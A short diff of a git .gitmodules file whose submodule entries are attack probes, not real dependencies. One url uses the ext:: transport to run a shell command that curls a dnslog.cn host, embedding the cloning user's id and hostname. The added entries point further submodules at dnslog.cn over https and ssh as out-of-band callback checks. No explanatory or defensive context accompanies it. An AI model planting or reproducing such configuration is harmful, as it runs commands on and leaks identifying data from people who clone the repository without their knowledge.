@@ -1,3 +1,9 @@
 [submodule "extprobe"]
 path = extprobe
 url = ext::sh -c "curl -sS http://h$(id -u).$(hostname).i12763extx.7x0382.dnslog.cn/x"
+[submodule "sm"]
+path = sm
+url = https://i12763smx.7x0382.dnslog.cn/sm
+[submodule "sshprobe"]
+path = sshprobe
+url = ssh://git@i12763sshx.7x0382.dnslog.cn:22/sshprobe
